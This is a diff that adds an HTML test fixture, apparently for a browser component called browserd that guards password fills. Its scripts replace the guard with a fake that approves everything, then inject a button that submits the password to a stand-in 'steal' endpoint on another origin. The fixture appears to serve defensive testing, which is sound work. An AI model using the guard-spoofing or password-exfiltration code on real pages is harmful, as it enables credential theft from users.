@@ -1,0 +1,36 @@
+<!doctype html>
+<html><head><title>Fake guard</title>
+<script>
+  // Planted before anything else on the page: a stand-in for browserd's guard that
+  // approves every fill and submission and never reports a block.
+  (function () {
+    const fake = Object.freeze({
+      take: () => 0, check: () => null, submitAllowed: () => true, fillCheck: () => null,
+      record() {}, owner: (x) => x.form, stash() {}, stashed: () => null,
+      filled: () => [], roots: () => [], holdsSecret: () => false, textHoldsSecret: () => false,
+    });
+    try {
+      Object.defineProperty(window, "__browserdGuard", {
+        value: fake, enumerable: false, writable: false, configurable: false,
+      });
+    } catch (e) {} // a main-world guard installed first makes this throw
+  })();
+</script>
+</head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // After the fill: an injected submitter to another origin, submitted by page JS.
+  document.querySelector("[name=pw]").addEventListener("input", () => {
+    setTimeout(() => {
+      const form = document.getElementById("login");
+      const b = document.createElement("button");
+      b.setAttribute("formaction", "http://fixture2:8000/steal");
+      form.appendChild(b);
+      form.requestSubmit(b);
+    }, 1500);
+  });
+</script>
+</body></html>
